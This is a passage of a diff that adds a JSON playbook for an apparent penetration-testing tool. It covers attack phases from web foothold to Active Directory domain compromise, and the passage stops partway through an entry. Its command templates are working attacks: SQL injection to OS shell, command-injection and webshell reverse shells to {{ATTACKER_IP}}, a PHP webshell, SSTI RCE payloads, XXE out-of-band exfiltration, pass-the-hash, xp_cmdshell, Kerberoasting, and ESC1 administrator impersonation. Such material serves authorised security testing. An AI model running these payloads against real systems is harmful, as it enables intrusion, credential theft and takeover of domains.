+        "purpose": "Spray 1 or 2 high-probability passwords (e.g., Spring2024!, Welcome123!) across all discovered user accounts.",
+        "whatToLookFor": [
+          "[+] STATUS_SUCCESS / Pwn3d! indicators",
+          "Accounts requiring password change on next logon"
+        ],
+        "playbookId": "phase-03-foothold",
+        "triggers": {}
+      },
+      {
+        "id": "foothold-web-sqli",
+        "title": "SQL Injection: Auth Bypass, Dump & RCE",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443,
+            8000,
+            8888
+          ],
+          "services": [
+            "http",
+            "https",
+            "http-proxy",
+            "http-alt"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Manual Boolean / Error Probe",
+            "cmd": "curl -s \"http://{{TARGET}}/item?id=1'\" ; curl -s \"http://{{TARGET}}/item?id=1'--+-\"",
+            "note": "A broken response on a lone quote and a normal one on '-- - strongly suggests injection."
+          },
+          {
+            "title": "Login Form Auth Bypass Payloads",
+            "cmd": "# username field:  ' OR 1=1-- -   |   admin'-- -   |   ') OR ('1'='1",
+            "note": "Classic tautology payloads to bypass authentication on vulnerable login forms."
+          },
+          {
+            "title": "sqlmap Automated Enumeration",
+            "cmd": "sqlmap -u 'http://{{TARGET}}/item?id=1' --batch --dbs --threads=4",
+            "note": "Fingerprint the DBMS and list databases; add --tables --dump to extract user/credential tables."
+          },
+          {
+            "title": "sqlmap to OS Shell (stacked queries / xp_cmdshell / INTO OUTFILE)",
+            "cmd": "sqlmap -u 'http://{{TARGET}}/item?id=1' --batch --os-shell",
+            "note": "Attempt direct OS command execution where the DBMS and privileges allow (MSSQL xp_cmdshell, MySQL FILE priv, PostgreSQL)."
+          }
+        ],
+        "produces": [
+          {
+            "type": "sqli-vuln",
+            "title": "SQL Injection Confirmed"
+          },
+          {
+            "type": "valid-credential",
+            "title": "Credentials Dumped via SQLi"
+          },
+          {
+            "type": "web-rce",
+            "title": "Web RCE / OS Shell Achieved"
+          }
+        ],
+        "edges": [
+          {
+            "type": "requires",
+            "target": "perhost-http-tech",
+            "note": "Needs mapped endpoints and parameters first"
+          },
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "Reuse dumped DB credentials against SMB, SSH, WinRM, and other portals"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Web application with form fields, URL parameters, or JSON bodies reachable"
+        ],
+        "purpose": "Confirm injectable parameters, bypass login forms, extract credential tables, and (on supported stacks) pivot to OS command execution.",
+        "whatToLookFor": [
+          "SQL errors, differing content length on true/false conditions, or time delays on SLEEP() payloads",
+          "Dumped users/passwords/hashes tables → feed to the Loot Locker and crack offline",
+          "FILE/write privileges (MySQL INTO OUTFILE, MSSQL xp_cmdshell) enabling webshell drop or RCE"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-web-cmdi",
+        "title": "OS Command Injection",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443,
+            8000,
+            8888
+          ],
+          "services": [
+            "http",
+            "https",
+            "http-proxy",
+            "http-alt"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Injection Separators to Try",
+            "cmd": "# ;id   |   | id   |   || id   |   & id   |   `id`   |   $(id)   |   %0aid (newline)",
+            "note": "Append these to a parameter value; a successful uid=/gid= in the response confirms execution."
+          },
+          {
+            "title": "Blind OOB / Time-Based Confirmation",
+            "cmd": "curl -s \"http://{{TARGET}}/ping?host=127.0.0.1%3B%20sleep%205\"",
+            "note": "If the response is delayed ~5s, command execution is blind but present. Swap sleep for a curl/nslookup to your box for OOB proof."
+          },
+          {
+            "title": "commix Automated Exploitation",
+            "cmd": "commix --url='http://{{TARGET}}/ping?host=127.0.0.1' -p host --os-cmd='id'",
+            "note": "Automatically detect and exploit command injection, then drop to an interactive pseudo-shell."
+          },
+          {
+            "title": "Spawn Reverse Shell",
+            "cmd": "# payload:  ;bash -c 'bash -i >& /dev/tcp/{{ATTACKER_IP}}/443 0>&1'   (URL-encode before sending)",
+            "note": "Catch with nc -lvnp 443 on your attacking host once execution is confirmed."
+          }
+        ],
+        "produces": [
+          {
+            "type": "cmd-injection",
+            "title": "Command Injection Confirmed"
+          },
+          {
+            "type": "web-rce",
+            "title": "Web RCE / Reverse Shell"
+          },
+          {
+            "type": "shell-obtained",
+            "title": "Interactive Shell Established"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-attack-hunting",
+            "note": "Search config files and history for reusable secrets"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Feature that likely shells out (network tools, file processing, export/convert, admin utilities)"
+        ],
+        "purpose": "Inject shell metacharacters into parameters passed to system calls (ping, DNS lookup, file conversion, export features) to run arbitrary commands.",
+        "whatToLookFor": [
+          "Command output (uid=, directory listings) reflected in the HTTP response",
+          "Timing delays or OOB DNS/HTTP callbacks for blind injection",
+          "The service account context (www-data, apache, IIS APPPOOL) you land as"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-web-lfi",
+        "title": "Local File Inclusion → RCE",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443,
+            8000,
+            8888
+          ],
+          "services": [
+            "http",
+            "https",
+            "http-proxy",
+            "http-alt"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Baseline File Read",
+            "cmd": "curl -s 'http://{{TARGET}}/?page=../../../../etc/passwd' ; curl -s 'http://{{TARGET}}/?page=....//....//....//etc/passwd'",
+            "note": "Confirm traversal; try nested ....// to defeat naive ../ stripping. On Windows target C:\\Windows\\win.ini."
+          },
+          {
+            "title": "PHP Wrapper Source Disclosure",
+            "cmd": "curl -s 'http://{{TARGET}}/?page=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+            "note": "Exfiltrate PHP source (DB creds, hidden endpoints) without executing it."
+          },
+          {
+            "title": "LFI to RCE via data:// or Log Poisoning",
+            "cmd": "curl -s 'http://{{TARGET}}/?page=data://text/plain,<?php system($_GET[c]);?>&c=id'",
+            "note": "If allow_url_include is on, data:// runs inline PHP. Otherwise poison /var/log/apache2/access.log via a crafted User-Agent and include it."
+          },
+          {
+            "title": "FUZZ for Includable Files",
+            "cmd": "ffuf -u 'http://{{TARGET}}/?page=FUZZ' -w /usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt -fs 0",
+            "note": "Spray a curated LFI payload list to find working traversal and wrapper combinations."
+          }
+        ],
+        "produces": [
+          {
+            "type": "lfi-vuln",
+            "title": "Local File Inclusion Confirmed"
+          },
+          {
+            "type": "valid-credential",
+            "title": "Source / Config Disclosed"
+          },
+          {
+            "type": "web-rce",
+            "title": "LFI Escalated to RCE"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "Reuse DB/app credentials recovered from source or config files"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "A parameter that loads a file/page/template (page=, file=, lang=, template=, view=)"
+        ],
+        "purpose": "Read sensitive files through include()/path parameters, then escalate to code execution via log poisoning, PHP wrappers, or session files.",
+        "whatToLookFor": [
+          "Contents of /etc/passwd, web.config, or application source in the response",
+          "Writable/readable log files, PHP session paths, or /proc/self/environ for poisoning",
+          "allow_url_include / allow_url_fopen enabling data:// and RFI"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-web-upload",
+        "title": "Arbitrary File Upload → Webshell",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443,
+            8000,
+            8888
+          ],
+          "services": [
+            "http",
+            "https",
+            "http-proxy",
+            "http-alt"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Generate a Webshell",
+            "cmd": "echo '<?php system($_GET[\"c\"]); ?>' > shell.php   # or: weevely generate <pass> shell.php",
+            "note": "Minimal PHP webshell; use .phtml/.php5/.phar or language-appropriate (.aspx, .jsp) depending on the stack."
+          },
+          {
+            "title": "Common Filter Bypasses",
+            "cmd": "# shell.php.jpg | shell.pHp | shell.php%00.jpg | double ext | magic bytes GIF89a; | Content-Type: image/png",
+            "note": "Rotate extension, case, null-byte, double-extension, magic-byte, and MIME tricks against the validator."
+          },
+          {
+            "title": "Trigger & Execute",
+            "cmd": "curl -s 'http://{{TARGET}}/uploads/shell.php?c=id'",
+            "note": "Locate the upload path (often /uploads, /files, /images) then call the shell with a command."
+          },
+          {
+            "title": "Upgrade to Reverse Shell",
+            "cmd": "curl -s 'http://{{TARGET}}/uploads/shell.php' --data-urlencode 'c=bash -c \"bash -i >& /dev/tcp/{{ATTACKER_IP}}/443 0>&1\"'",
+            "note": "Catch with nc -lvnp 443 to move from command execution to an interactive shell."
+          }
+        ],
+        "produces": [
+          {
+            "type": "file-upload-vuln",
+            "title": "Unrestricted File Upload"
+          },
+          {
+            "type": "webshell-uploaded",
+            "title": "Webshell Deployed"
+          },
+          {
+            "type": "web-rce",
+            "title": "Web RCE via Upload"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-attack-hunting",
+            "note": "Search application config and OS for reusable secrets"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "An upload feature (avatar, document, import, attachment) with a reachable storage path"
+        ],
+        "purpose": "Bypass upload filters to plant a server-side script (webshell) and obtain command execution in the web root.",
+        "whatToLookFor": [
+          "HTTP 200 and a predictable storage URL for the uploaded file",
+          "Which checks are enforced (extension, MIME, magic bytes, size) and which can be bypassed",
+          "Alternate executable extensions the web server maps (.phtml, .phar, .asp, .aspx, .jsp)"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-web-ssti",
+        "title": "Server-Side Template Injection → RCE",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443,
+            8000,
+            8888
+          ],
+          "services": [
+            "http",
+            "https",
+            "http-proxy",
+            "http-alt"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Polyglot Detection Probe",
+            "cmd": "# submit:  ${{7*7}}  and  {{7*7}}  and  <%= 7*7 %>  and  #{7*7}",
+            "note": "A reflected 49 indicates template evaluation; which payload fires identifies the engine."
+          },
+          {
+            "title": "Jinja2 (Python) RCE",
+            "cmd": "{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}",
+            "note": "Classic Jinja2 sandbox escape to OS command execution."
+          },
+          {
+            "title": "Twig (PHP) RCE",
+            "cmd": "{{ ['id']|filter('system') }}",
+            "note": "Twig filter abuse to invoke system(). Freemarker: <#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}."
+          },
+          {
+            "title": "tplmap Automated",
+            "cmd": "tplmap -u 'http://{{TARGET}}/page?name=John' --os-shell",
+            "note": "Automatically fingerprint the engine and attempt an OS shell."
+          }
+        ],
+        "produces": [
+          {
+            "type": "ssti-vuln",
+            "title": "SSTI Confirmed"
+          },
+          {
+            "type": "web-rce",
+            "title": "Web RCE via SSTI"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Input reflected into a rendered page (profile names, search, email templates, error pages)"
+        ],
+        "purpose": "Detect when user input is rendered by a template engine (Jinja2, Twig, Freemarker, Velocity) and escalate to command execution.",
+        "whatToLookFor": [
+          "Arithmetic payloads evaluated (7*7 → 49) rather than echoed literally",
+          "Which engine responds (dictates the exploit payload)",
+          "Command output returned inline, confirming RCE"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-web-xxe",
+        "title": "XML External Entity (XXE) → File Read / SSRF",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443,
+            8000,
+            8888
+          ],
+          "services": [
+            "http",
+            "https",
+            "http-proxy",
+            "http-alt"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Classic In-Band File Read",
+            "cmd": "# body:\n# <?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+            "note": "Define an external entity pointing at a local file and reference it where the response echoes the value."
+          },
+          {
+            "title": "Send the Payload",
+            "cmd": "curl -s -X POST 'http://{{TARGET}}/api/xml' -H 'Content-Type: application/xml' --data-binary @xxe.xml",
+            "note": "Submit the crafted XML; the targeted file content appears in the reflected element."
+          },
+          {
+            "title": "SSRF to Internal Service",
+            "cmd": "# <!ENTITY x SYSTEM \"http://127.0.0.1:8080/admin\">   or cloud metadata http://169.254.169.254/latest/meta-data/",
+            "note": "Swap the file:// URI for an internal http:// target to pivot through the server."
+          },
+          {
+            "title": "Blind OOB Exfiltration",
+            "cmd": "# host an external DTD on your box, reference it to leak file contents via a parameterised entity to your server",
+            "note": "Use when the response is not reflected; the parser calls back to your DTD with the data."
+          }
+        ],
+        "produces": [
+          {
+            "type": "xxe-vuln",
+            "title": "XXE Confirmed"
+          },
+          {
+            "type": "valid-credential",
+            "title": "Internal File / Config Disclosed"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "perhost-http-tech",
+            "note": "Enumerate internal-only services exposed through the XXE/SSRF primitive"
+          }
+        ],
+        "priority": "medium",
+        "prerequisites": [
+          "An endpoint that accepts XML (SOAP, SAML, file import, API with Content-Type: application/xml)"
+        ],
+        "purpose": "Abuse an XML parser that resolves external entities to read local files, reach internal services (SSRF), or exfiltrate data out-of-band.",
+        "whatToLookFor": [
+          "File contents (/etc/passwd, win.ini) reflected in the XML response",
+          "SSRF reachability of 127.0.0.1 services and cloud metadata endpoints",
+          "Out-of-band callbacks to your listener for blind cases"
+        ],
+        "playbookId": "phase-03-foothold"
+      },
+      {
+        "id": "foothold-web-idor",
+        "title": "IDOR, Forced Browsing & Parameter Tampering",
+        "phase": "foothold",
+        "triggers": {
+          "ports": [
+            80,
+            443,
+            8080,
+            8443,
+            8000,
+            8888
+          ],
+          "services": [
+            "http",
+            "https",
+            "http-proxy",
+            "http-alt"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Horizontal IDOR Sweep",
+            "cmd": "ffuf -u 'http://{{TARGET}}/api/invoice/FUZZ' -H 'Cookie: session={{SESSION}}' -w <(seq 1 500) -mc 200 -fr 'Not authorized'",
+            "note": "Enumerate object IDs you should not own; 200s for others’ records confirm IDOR."
+          },
+          {
+            "title": "Vertical Escalation / Role Tamper",
+            "cmd": "# change role=user→role=admin, isAdmin:false→true in body/JWT/cookie; or browse /admin, /manage, /api/admin directly",
+            "note": "Test whether privileged endpoints and parameters are enforced server-side."
+          },
+          {
+            "title": "Forced Browsing to Hidden Functions",
+            "cmd": "ffuf -u 'http://{{TARGET}}/FUZZ' -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -H 'Cookie: session={{SESSION}}' -mc 200,302,403",
+            "note": "Discover admin/debug/dev endpoints that lack authorization checks."
+          }
+        ],
+        "produces": [
+          {
+            "type": "idor-vuln",
+            "title": "Broken Access Control (IDOR)"
+          },
+          {
+            "type": "web-admin-portal",
+            "title": "Privileged Function Reached"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "Harvest other users’ credentials/tokens exposed via broken access control"
+          }
+        ],
+        "priority": "medium",
+        "prerequisites": [
+          "Authenticated or semi-authenticated access, or object references in requests (id=, uuid, user=, role=)"
+        ],
+        "purpose": "Manipulate identifiers, roles, and hidden endpoints to access other users’ data or administrative functions.",
+        "whatToLookFor": [
+          "Other users’ records returned by incrementing/altering IDs or UUIDs",
+          "Admin functionality reachable by low-privilege users or direct URL",
+          "Client-side-only access control (hidden buttons, role flags) enforced nowhere else"
+        ],
+        "playbookId": "phase-03-foothold"
+      }
+    ]
+  },
+  {
+    "id": "phase-04-cred-mgmt",
+    "title": "Credential Management",
+    "kind": "methodology",
+    "description": "Systematically validate discovered credentials against SMB, WinRM, RDP, WMI, MSSQL, SSH, and LDAP to determine access levels.",
+    "triggers": {},
+    "order": 4,
+    "techniques": [
+      {
+        "id": "cred-mgmt-validate",
+        "title": "Systematic Credential Validation",
+        "phase": "credentials",
+        "triggers": {
+          "requiresCreds": true
+        },
+        "commands": [
+          {
+            "title": "Validate against SMB",
+            "cmd": "nxc smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'",
+            "note": "Test SMB authentication (checks for Pwn3d! indicating local administrator privileges)."
+          },
+          {
+            "title": "Validate against WinRM",
+            "cmd": "nxc winrm {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'",
+            "note": "Check if user is a member of Remote Management Users or Administrators."
+          },
+          {
+            "title": "Validate against LDAP",
+            "cmd": "nxc ldap {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'",
+            "note": "Verify domain user authentication against Active Directory LDAP."
+          },
+          {
+            "title": "Validate against MSSQL",
+            "cmd": "nxc mssql {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d {{DOMAIN|corp.local}}",
+            "note": "Test Windows integrated authentication to SQL Server database."
+          }
+        ],
+        "produces": [
+          {
+            "type": "local-admin-access",
+            "title": "Local Administrator Rights Confirmed"
+          },
+          {
+            "type": "winrm-access",
+            "title": "Interactive WinRM Access Confirmed"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-winrm",
+            "note": "Spawn interactive remote shell if WinRM is valid"
+          },
+          {
+            "type": "leadsTo",
+            "target": "ad-enum-bloodhound",
+            "note": "Collect domain graph data using validated domain account"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "At least one candidate username + password or NTLM hash"
+        ],
+        "purpose": "Determine where discovered credentials work, whether the account has administrative rights (Pwn3d!), and whether Pass-The-Hash is permitted.",
+        "whatToLookFor": [
+          "[+] (Success) vs [-] (Logon failure)",
+          "(Pwn3d!) badge indicating Local Administrator or Administrator group membership"
+        ],
+        "playbookId": "phase-04-cred-mgmt"
+      },
+      {
+        "id": "cred-mgmt-winrm",
+        "title": "WinRM Interactive Shell Access",
+        "phase": "credentials",
+        "triggers": {
+          "ports": [
+            5985,
+            5986
+          ],
+          "requiresCreds": true
+        },
+        "commands": [
+          {
+            "title": "Evil-WinRM Password Login",
+            "cmd": "evil-winrm -i {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'",
+            "note": "Connect to WinRM endpoint with plaintext password."
+          },
+          {
+            "title": "Evil-WinRM Pass-The-Hash Login",
+            "cmd": "evil-winrm -i {{TARGET}} -u '{{USERNAME}}' -H '{{HASH}}'",
+            "note": "Connect using NTLM hash without knowing plaintext password."
+          }
+        ],
+        "produces": [
+          {
+            "type": "shell-obtained",
+            "title": "Interactive Shell Established"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "win-foot-whoami",
+            "note": "Perform initial host triage upon obtaining shell"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "WinRM authentication confirmed valid for user"
+        ],
+        "purpose": "Establish fully interactive PowerShell remote session on target using Evil-WinRM.",
+        "whatToLookFor": [
+          "*Evil-WinRM* PS C:\\Users\\... prompt established"
+        ],
+        "playbookId": "phase-04-cred-mgmt"
+      },
+      {
+        "id": "cred-mgmt-mssql",
+        "title": "MSSQL Remote Code Execution (xp_cmdshell)",
+        "phase": "credentials",
+        "triggers": {
+          "ports": [
+            1433
+          ],
+          "requiresCreds": true
+        },
+        "commands": [
+          {
+            "title": "Connect with impacket-mssqlclient",
+            "cmd": "impacket-mssqlclient {{DOMAIN|}}{{DOMAIN|\\}}{{USERNAME}}:'{{PASSWORD}}'@{{TARGET}} -windows-auth",
+            "note": "Interactive SQL query shell with automatic command execution support."
+          },
+          {
+            "title": "Enable & Execute xp_cmdshell",
+            "cmd": "EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami';",
+            "note": "Enable xp_cmdshell procedure and test command execution."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "win-privesc-tokens",
+            "note": "Service accounts running MSSQL almost always possess SeImpersonatePrivilege"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "MSSQL credentials confirmed"
+        ],
+        "purpose": "Connect to MSSQL database and execute OS commands via sp_configure xp_cmdshell.",
+        "whatToLookFor": [
+          "Output: nt service\\mssql$..., nt authority\\system, or domain service account"
+        ],
+        "playbookId": "phase-04-cred-mgmt"
+      }
+    ]
+  },
+  {
+    "id": "phase-05-ad-enum",
+    "title": "Active Directory Enumeration",
+    "kind": "methodology",
+    "description": "Enumerate Domain Users, Groups, Service Principal Names (SPNs), ACL permissions, GPOs, Trusts, Delegation, AD CS, and BloodHound graphs.",
+    "triggers": {},
+    "order": 5,
+    "techniques": [
+      {
+        "id": "ad-enum-users",
+        "title": "Domain Users & Description Secrets",
+        "phase": "enumeration",
+        "triggers": {
+          "requiresDomainCreds": true
+        },
+        "commands": [
+          {
+            "title": "NetExec Dump All Domain Users & Passwords in Description",
+            "cmd": "nxc ldap {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --users",
+            "note": "List domain users and flag passwords in descriptions."
+          },
+          {
+            "title": "Enumerate Domain Admins and Enterprise Admins",
+            "cmd": "nxc ldap {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --groups 'Domain Admins'",
+            "note": "Identify all members of Tier-0 privileged groups."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "ad-enum-spns",
+            "note": "Extract SPN tickets for offline cracking"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Valid domain credentials"
+        ],
+        "purpose": "Query LDAP for all active domain accounts, admin accounts, and passwords accidentally stored in User Description or Comment attributes.",
+        "whatToLookFor": [
+          "Cleartext passwords in description attributes (e.g. \"Password reset: Summer2023\")",
+          "Domain Admins and Enterprise Admins group membership"
+        ],
+        "playbookId": "phase-05-ad-enum"
+      },
+      {
+        "id": "ad-enum-spns",
+        "title": "SPN Enumeration & Kerberoasting Candidates",
+        "phase": "enumeration",
+        "triggers": {
+          "ports": [
+            88
+          ],
+          "requiresDomainCreds": true
+        },
+        "commands": [
+          {
+            "title": "List All Kerberoastable Service Accounts",
+            "cmd": "impacket-GetUserSPNs '{{DOMAIN|corp.local}}/{{USERNAME}}':'{{PASSWORD}}' -dc-ip {{TARGET}}",
+            "note": "List user accounts with SPNs without requesting tickets yet."
+          },
+          {
+            "title": "Request TGS Tickets (Kerberoasting)",
+            "cmd": "impacket-GetUserSPNs '{{DOMAIN|corp.local}}/{{USERNAME}}':'{{PASSWORD}}' -dc-ip {{TARGET}} -request -outputfile kerberoast.hashes",
+            "note": "Extract TGS hashes to file for offline Hashcat cracking."
+          }
+        ],
+        "produces": [
+          {
+            "type": "spn-discovered",
+            "title": "SPN / Service Accounts Discovered"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-attack-kerberoast",
+            "note": "Crack recovered TGS hashes using Hashcat"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Valid domain user credentials"
+        ],
+        "purpose": "Identify user accounts assigned Service Principal Names (SPNs) for services like MSSQL, HTTP, and CIFS.",
+        "whatToLookFor": [
+          "Service accounts (e.g., sqlservice, svc_backup, iis_svc)",
+          "Service accounts that belong to Domain Admins or high-privilege groups"
+        ],
+        "playbookId": "phase-05-ad-enum"
+      },
+      {
+        "id": "ad-enum-bloodhound",
+        "title": "BloodHound Graph Ingestion",
+        "phase": "enumeration",
+        "triggers": {
+          "requiresDomainCreds": true
+        },
+        "commands": [
+          {
+            "title": "Collect BloodHound Data via Python Collector",
+            "cmd": "bloodhound-python -u '{{USERNAME}}' -p '{{PASSWORD}}' -d {{DOMAIN|corp.local}} -dc {{TARGET}} -c All --zip",
+            "note": "Dump all AD graph relationships into timestamped zip archive for BloodHound GUI."
+          }
+        ],
+        "produces": [
+          {
+            "type": "bloodhound-collected",
+            "title": "BloodHound Data Collected"
+          },
+          {
+            "type": "abusable-acl-path",
+            "title": "Abusable ACL Path Discovered"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "ad-enum-adcs",
+            "note": "Check for misconfigured certificate templates (ESC1-ESC8)"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Valid domain credentials"
+        ],
+        "purpose": "Collect all domain relationships, ACL permissions, group memberships, session data, and delegation properties for graph analysis.",
+        "whatToLookFor": [
+          "Shortest Paths to Domain Admins",
+          "GenericAll, GenericWrite, WriteDacl, WriteOwner on privileged groups or users",
+          "Constrained and Unconstrained Delegation paths"
+        ],
+        "playbookId": "phase-05-ad-enum"
+      },
+      {
+        "id": "ad-enum-adcs",
+        "title": "AD CS Vulnerability Audit (Certipy)",
+        "phase": "enumeration",
+        "triggers": {
+          "requiresDomainCreds": true
+        },
+        "commands": [
+          {
+            "title": "Certipy Find Vulnerable Certificate Templates",
+            "cmd": "certipy find -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -dc-ip {{TARGET}} -vulnerable -stdout",
+            "note": "Check for ESC1, ESC2, ESC3, ESC4, ESC8 vulnerabilities."
+          }
+        ],
+        "produces": [
+          {
+            "type": "adcs-esc1",
+            "title": "AD CS ESC1 Misconfiguration Discovered"
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-attack-adcs-esc1",
+            "note": "Impersonate Domain Administrator via vulnerable certificate template"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Valid domain user credentials"
+        ],
+        "purpose": "Scan Active Directory Certificate Services for vulnerable certificate templates permitting instant Domain Admin impersonation.",
+        "whatToLookFor": [
+          "[!] ESC1: Enrollee Supplies Subject & Client Authentication enabled",
+          "[!] ESC8: NTLM Relay to AD CS HTTP Web Enrollment endpoints"
+        ],
+        "playbookId": "phase-05-ad-enum"
+      }
+    ]
+  },
+  {
+    "id": "phase-06-cred-attacks",
+    "title": "Credential Attacks",
+    "kind": "methodology",
+    "description": "Execute Kerberoasting, AS-REP roasting cracking, SYSVOL/GPO password searches, web backup hunting, and offline hash recovery.",
+    "triggers": {},
+    "order": 6,
+    "techniques": [
+      {
+        "id": "cred-attack-kerberoast",
+        "title": "Offline Kerberoast Cracking (Hashcat)",
+        "phase": "credentials",
+        "triggers": {
+          "requiresFindings": [
+            "spn-discovered"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Hashcat Kerberos 5 TGS Cracking (Mode 13100)",
+            "cmd": "hashcat -m 13100 kerberoast.hashes /usr/share/wordlists/rockyou.txt -o cracked_spn.txt",
+            "note": "Crack Kerberoast hashes using wordlist."
+          },
+          {
+            "title": "Display Cracked Plaintext Passwords",
+            "cmd": "hashcat -m 13100 kerberoast.hashes --show",
+            "note": "Show cracked plaintext credentials from hashcat potfile."
+          }
+        ],
+        "produces": [
+          {
+            "type": "service-cred-cracked",
+            "title": "Service Account Password Cracked"
+          }
+        ],
+        "edges": [
+          {
+            "type": "enables",
+            "target": "cred-mgmt-validate",
+            "note": "Enables credential validation across SMB, WinRM, and LDAP upon cracking password"
+          },
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "Check where cracked service account can log in"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "TGS ticket hashes recovered from SPN enumeration"
+        ],
+        "purpose": "Perform dictionary and mask attacks against Kerberos TGS ticket hashes to recover plaintext service account passwords.",
+        "whatToLookFor": [
+          "Plaintext passwords for service accounts (e.g. sqlservice:Database2021!)"
+        ],
+        "playbookId": "phase-06-cred-attacks"
+      },
+      {
+        "id": "cred-attack-hunting",
+        "title": "GPP cpassword & SYSVOL Script Hunting",
+        "phase": "credentials",
+        "triggers": {
+          "ports": [
+            445
+          ]
+        },
+        "commands": [
+          {
+            "title": "NetExec Search SYSVOL for GPP Passwords",
+            "cmd": "nxc smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M gpp_password",
+            "note": "Automated extraction and decryption of cpassword attributes in SYSVOL."
+          },
+          {
+            "title": "Search SYSVOL for Scripts and Configs",
+            "cmd": "smbclient //{{TARGET}}/sysvol -U '{{USERNAME}}%{{PASSWORD}}' -c 'prompt OFF; recurse ON; mget *.vbs *.bat *.ps1 *.xml'",
+            "note": "Download scripts distributed via GPO to workstations."
+          }
+        ],
+        "edges": [
+          {
+            "type": "leadsTo",
+            "target": "cred-mgmt-validate",
+            "note": "GPP passwords frequently belong to local Administrator accounts"
+          }
+        ],
+        "priority": "high",
+        "prerequisites": [
+          "Read access to Domain Controller SYSVOL share"
+        ],
+        "purpose": "Search domain SYSVOL share for Groups.xml, Services.xml, and scripts containing legacy GPP cpassword attributes.",
+        "whatToLookFor": [
+          "cpassword=\"...\" in Groups.xml (decrypted instantly with known Microsoft AES key)",
+          "Hardcoded credentials in startup/login scripts"
+        ],
+        "playbookId": "phase-06-cred-attacks"
+      },
+      {
+        "id": "cred-attack-adcs-esc1",
+        "title": "Impersonate Domain Admin via Certipy (ESC1)",
+        "phase": "credentials",
+        "triggers": {
+          "requiresFindings": [
+            "adcs-esc1"
+          ]
+        },
+        "commands": [
+          {
+            "title": "Request Certificate Impersonating Administrator",
+            "cmd": "certipy req -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -ca '{{DOMAIN}}-CA' -template 'VulnerableTemplate' -upn 'administrator@{{DOMAIN|corp.local}}' -dc-ip {{TARGET}}",
+            "note": "Enroll in vulnerable template with administrator UPN SAN."
+          },
+          {
+            "title": "Authenticate with Certificate and Retrieve Administrator NT Hash / TGT",
+            "cmd": "certipy auth -pfx administrator.pfx -dc-ip {{TARGET}}",
